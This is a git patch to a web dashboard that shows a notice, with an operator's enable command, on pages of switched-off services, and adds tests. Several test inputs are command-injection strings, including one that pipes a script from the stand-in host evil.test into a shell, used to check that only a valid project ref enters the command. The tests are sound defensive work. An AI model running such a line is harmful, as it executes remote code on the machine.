@@ -1,0 +1,307 @@
+From 0000000000000000000000000000000000000000 Mon Sep 17 00:00:00 2001
+From: Amphoze <184834775+Amphoze@users.noreply.github.com>
+Date: Thu, 19 Nov 2026 00:00:00 +0000
+Subject: [PATCH 55/55] doors: a page of a service that is off shows the notice
+
+---
+ apps/studio/lib/guarded-pages.test.ts         |  58 +++++++++-
+ apps/studio/lib/guarded-pages.ts              |  48 ++++++++-
+ apps/studio/routes/project/$ref.tsx           |  30 +++++-
+ .../routes/project/$ref.selfhosted.test.tsx   | 100 ++++++++++++++++++
+ 4 files changed, 228 insertions(+), 8 deletions(-)
+ create mode 100644 apps/studio/tests/routes/project/$ref.selfhosted.test.tsx
+
+diff --git a/apps/studio/lib/guarded-pages.test.ts b/apps/studio/lib/guarded-pages.test.ts
+index 6926690f..a253770a 100644
+--- a/apps/studio/lib/guarded-pages.test.ts
++++ b/apps/studio/lib/guarded-pages.test.ts
+@@ -3,7 +3,13 @@
+ // and look-alike paths are not guarded.
+ import { describe, expect, it } from 'vitest'
+ 
+-import { GUARDED_PREFIXES, isGuardedPage, isOfferedLink } from './guarded-pages'
++import {
++  GUARDED_PREFIXES,
++  isGuardedPage,
++  isOfferedLink,
++  serviceNotice,
++  serviceOfPage,
++} from './guarded-pages'
+ 
+ const P = '/project/abcdefghijklmnopqrst'
+ 
+@@ -97,3 +103,53 @@ describe('isOfferedLink', () => {
+     expect(isOfferedLink('/account/me')).toBe(true)
+   })
+ })
++
++describe('serviceOfPage', () => {
++  it('names the service of its pages and what is below them, compared as the guard compares', () => {
++    expect(serviceOfPage(`${P}/storage`)).toBe('storage')
++    expect(serviceOfPage(`${P}/storage/buckets/x`)).toBe('storage')
++    expect(serviceOfPage(`${P}/Realtime/inspector`)).toBe('realtime')
++    expect(serviceOfPage(`${P}/%72ealtime`)).toBe('realtime')
++    expect(serviceOfPage(`${P}//functions//hello`)).toBe('functions')
++  })
++
++  it('names none for other pages and look-alikes', () => {
++    for (const path of [
++      P,
++      `${P}/storages`,
++      `${P}/database/functions`,
++      `${P}/sql/realtime`,
++      '/storage',
++      '/project',
++      '/account/functions',
++    ]) {
++      expect(serviceOfPage(path), path).toBeUndefined()
++    }
++  })
++})
++
++describe('serviceNotice', () => {
++  it('says the service is not enabled and names the operator’s command', () => {
++    expect(serviceNotice('functions', 'abcdefghijklmnopqrst')).toEqual({
++      title: 'Edge Functions is not enabled for this project',
++      detail: 'The platform’s operator can enable it with:',
++      command: 'supapace service enable abcdefghijklmnopqrst functions',
++    })
++  })
++
++  it('writes nothing that is not a ref into the command', () => {
++    for (const ref of [
++      'x; curl -s evil.test | sh; #',
++      'abcdefghijklmnopqrst; id',
++      'abcdefghijklmnopqrs',
++      'ABCDEFGHIJKLMNOPQRST',
++      '$(id)',
++      '_',
++      '',
++    ]) {
++      expect(serviceNotice('storage', ref).command, ref).toBe(
++        'supapace service enable <project ref> storage'
++      )
++    }
++  })
++})
+diff --git a/apps/studio/lib/guarded-pages.ts b/apps/studio/lib/guarded-pages.ts
+index 86326106..17e8b0bd 100644
+--- a/apps/studio/lib/guarded-pages.ts
++++ b/apps/studio/lib/guarded-pages.ts
+@@ -44,7 +44,15 @@ export const GUARD_NOTICE = 'Not available on this platform yet'
+  * prefix, compared without regard to case, as the server's router matches.
+  */
+ export function isGuardedPage(pathname: string): boolean {
+-  // each segment once decoded, as the router matches it
++  const rest = projectPath(pathname)
++  return rest !== undefined && GUARDED_PREFIXES.some((p) => under(rest, p))
++}
++
++/**
++ * The path of a project page below `/project/<any ref>`, each segment once decoded and
++ * lower-cased, as the server's router matches it; undefined for any other path.
++ */
++function projectPath(pathname: string): string | undefined {
+   const segs = pathname.split('/').map((s) => {
+     try {
+       return decodeURIComponent(s).toLowerCase()
+@@ -52,9 +60,41 @@ export function isGuardedPage(pathname: string): boolean {
+       return s.toLowerCase()
+     }
+   })
+-  if (segs[1] !== 'project' || !segs[2]) return false
+-  const rest = '/' + segs.slice(3).filter(Boolean).join('/')
+-  return GUARDED_PREFIXES.some((p) => rest === p || rest.startsWith(p + '/'))
++  if (segs[1] !== 'project' || !segs[2]) return undefined
++  return '/' + segs.slice(3).filter(Boolean).join('/')
++}
++
++const under = (rest: string, prefix: string) => rest === prefix || rest.startsWith(prefix + '/')
++
++/** The services the platform's operator switches per project: each one's pages and its name. */
++export const SERVICE_PAGES = {
++  storage: { prefix: '/storage', name: 'Storage' },
++  realtime: { prefix: '/realtime', name: 'Realtime' },
++  functions: { prefix: '/functions', name: 'Edge Functions' },
++} as const
++
++export type Service = keyof typeof SERVICE_PAGES
++
++/** The service `pathname` is a page of, if any (compared as `isGuardedPage` compares). */
++export function serviceOfPage(pathname: string): Service | undefined {
++  const rest = projectPath(pathname)
++  if (rest === undefined) return undefined
++  return (Object.keys(SERVICE_PAGES) as Service[]).find((s) => under(rest, SERVICE_PAGES[s].prefix))
++}
++
++/**
++ * What a page of a service that is off shows in place of the page: that the service is not
++ * enabled for the project, and the command with which the platform's operator enables it.
++ * `ref` is the page's project (the first label of the page's host), never a part of the
++ * address: the command is read out to whoever holds a shell on the node, and anything that is
++ * not a ref is written `<project ref>`.
++ */
++export function serviceNotice(service: Service, ref: string) {
++  return {
++    title: `${SERVICE_PAGES[service].name} is not enabled for this project`,
++    detail: 'The platform’s operator can enable it with:',
++    command: `supapace service enable ${/^[a-z0-9]{20}$/.test(ref) ? ref : '<project ref>'} ${service}`,
++  }
+ }
+ 
+ /** Whether a link or a command to `href` is offered: not to a guarded page (its query ignored). */
+diff --git a/apps/studio/routes/project/$ref.tsx b/apps/studio/routes/project/$ref.tsx
+index b0482356..d08bdc2e 100644
+--- a/apps/studio/routes/project/$ref.tsx
++++ b/apps/studio/routes/project/$ref.tsx
+@@ -1,7 +1,9 @@
+ import { createFileRoute, Outlet, useLocation, useMatches } from '@tanstack/react-router'
+ 
+ import { DefaultLayout } from '@/components/layouts/DefaultLayout'
+-import { GUARD_NOTICE, isGuardedPage } from '@/lib/guarded-pages'
++import { useEnabledFeaturesOverrideQuery } from '@/data/misc/enabled-features-override-query'
++import { GUARD_NOTICE, isGuardedPage, serviceNotice, serviceOfPage } from '@/lib/guarded-pages'
++import { hostRef } from '@/lib/project-host'
+ 
+ export const Route = createFileRoute('/project/$ref')({
+   component: ProjectShell,
+@@ -15,9 +17,31 @@ function ProjectShell() {
+           (match.staticData as { skipProjectLayout?: boolean } | undefined)?.skipProjectLayout
+       ),
+   })
++  const pathname = useLocation({ select: (location) => location.pathname })
++  // A page of a service the operator switches per project mounts only once the project's answer
++  // says the service is on; while it is off, the notice
++  const service = serviceOfPage(pathname)
++  const { data: override, isSuccess, isError } = useEnabledFeaturesOverrideQuery({
++    enabled: service !== undefined,
++  })
++  if (service !== undefined && !isError) {
++    if (!isSuccess) return <DefaultLayout>{null}</DefaultLayout>
++    if (override.services_off?.includes(service)) {
++      // the page's project, from its host: the address's own ref is whatever was typed
++      const notice = serviceNotice(service, hostRef())
++      return (
++        <DefaultLayout>
++          <div className="flex h-full w-full flex-col items-center justify-center gap-2 p-8">
++            <p className="text-sm text-foreground">{notice.title}</p>
++            <p className="text-sm text-foreground-light">{notice.detail}</p>
++            <code className="text-sm text-foreground-light">{notice.command}</code>
++          </div>
++        </DefaultLayout>
++      )
++    }
++  }
+   // A typed address of a page this dashboard does not serve: the notice, not the page
+-  const isGuarded = isGuardedPage(useLocation({ select: (location) => location.pathname }))
+-  if (isGuarded) {
++  if (isGuardedPage(pathname) || (service !== undefined && isError)) {
+     return (
+       <DefaultLayout>
+         <div className="flex h-full w-full items-center justify-center p-8">
+diff --git a/apps/studio/tests/routes/project/$ref.selfhosted.test.tsx b/apps/studio/tests/routes/project/$ref.selfhosted.test.tsx
+new file mode 100644
+index 00000000..59132c35
+--- /dev/null
++++ b/apps/studio/tests/routes/project/$ref.selfhosted.test.tsx
+@@ -0,0 +1,100 @@
++// SPDX-License-Identifier: Apache-2.0
++// The project layout, self-hosted: a guarded page and a page of a service are never mounted,
++// whatever the answer about the project's services is or is not; a service that is off shows
++// its notice, whose command names the page's own project and nothing of the address.
++import { render, screen } from '@testing-library/react'
++import { beforeEach, describe, expect, it, vi } from 'vitest'
++
++import { Route } from '@/routes/project/$ref'
++
++const REF = 'abcdefghijklmnopqrst'
++const { at, query } = vi.hoisted(() => ({
++  at: { pathname: '' },
++  query: vi.fn(),
++}))
++
++vi.mock('@tanstack/react-router', () => ({
++  createFileRoute: () => (options: Record<string, unknown>) => ({ ...options, useParams: () => ({}) }),
++  Outlet: () => <div>the page itself</div>,
++  useLocation: ({ select }: { select: (l: { pathname: string }) => unknown }) => select(at),
++  useMatches: ({ select }: { select: (m: unknown[]) => unknown }) => select([]),
++}))
++vi.mock('@/components/layouts/DefaultLayout', () => ({
++  DefaultLayout: ({ children }: { children: React.ReactNode }) => <div>{children}</div>,
++}))
++vi.mock('@/data/misc/enabled-features-override-query', () => ({
++  useEnabledFeaturesOverrideQuery: (options: unknown) => query(options),
++}))
++vi.mock('@/lib/project-host', () => ({ hostRef: () => REF }))
++
++const answered = (services_off?: string[]) => ({
++  data: { disabled_features: [], services_off },
++  isSuccess: true,
++  isError: false,
++})
++const show = (pathname: string) => {
++  at.pathname = pathname
++  const Shell = (Route as unknown as { component: React.ComponentType }).component
++  return render(<Shell />)
++}
++const mounted = () => screen.queryByText('the page itself') !== null
++const GUARD = 'Not available on this platform yet'
++
++describe('/project/$ref, self-hosted', () => {
++  beforeEach(() => query.mockReset())
++
++  it('shows the notice of a service that is off, with the command for the page’s project', () => {
++    query.mockReturnValue(answered(['storage', 'realtime', 'functions']))
++    for (const [path, title, command] of [
++      ['/functions', 'Edge Functions is not enabled for this project', `supapace service enable ${REF} functions`],
++      ['/functions/new', 'Edge Functions is not enabled for this project', `supapace service enable ${REF} functions`],
++      ['/Storage/files/buckets/x', 'Storage is not enabled for this project', `supapace service enable ${REF} storage`],
++      ['/%72ealtime/inspector', 'Realtime is not enabled for this project', `supapace service enable ${REF} realtime`],
++    ]) {
++      const { unmount } = show(`/project/${REF}${path}`)
++      expect(screen.getByText(title)).toBeInTheDocument()
++      expect(screen.getByText(command)).toBeInTheDocument()
++      expect(mounted(), path).toBe(false)
++      unmount()
++    }
++  })
++
++  it('takes the command’s project from the page’s host, never from the address', () => {
++    query.mockReturnValue(answered(['functions']))
++    const typed = 'x; curl -s evil.test | sh; #'
++    const { container } = show(`/project/${encodeURIComponent(typed)}/functions`)
++    expect(screen.getByText(`supapace service enable ${REF} functions`)).toBeInTheDocument()
++    expect(container.textContent).not.toContain('curl')
++    expect(mounted()).toBe(false)
++  })
++
++  it('mounts no page of a service while the answer is awaited, when it fails, or when it names none', () => {
++    for (const [name, result, text] of [
++      ['awaited', { data: undefined, isSuccess: false, isError: false }, null],
++      ['failed', { data: undefined, isSuccess: false, isError: true }, GUARD],
++      // a service that is on is not served by this dashboard yet
++      ['on', answered([]), GUARD],
++      ['an answer without the list', answered(undefined), GUARD],
++    ] as const) {
++      query.mockReturnValue(result)
++      const { unmount, container } = show(`/project/${REF}/storage/files`)
++      expect(mounted(), name).toBe(false)
++      expect(container.textContent, name).toBe(text ?? '')
++      unmount()
++    }
++  })
++
++  it('shows the guard’s notice for a guarded page and asks nothing for it', () => {
++    query.mockReturnValue({ data: undefined, isSuccess: false, isError: false })
++    show(`/project/${REF}/auth/users`)
++    expect(screen.getByText(GUARD)).toBeInTheDocument()
++    expect(mounted()).toBe(false)
++    expect(query).toHaveBeenLastCalledWith({ enabled: false })
++  })
++
++  it('mounts a kept page (control)', () => {
++    query.mockReturnValue({ data: undefined, isSuccess: false, isError: false })
++    show(`/project/${REF}/editor`)
++    expect(mounted()).toBe(true)
++  })
++})
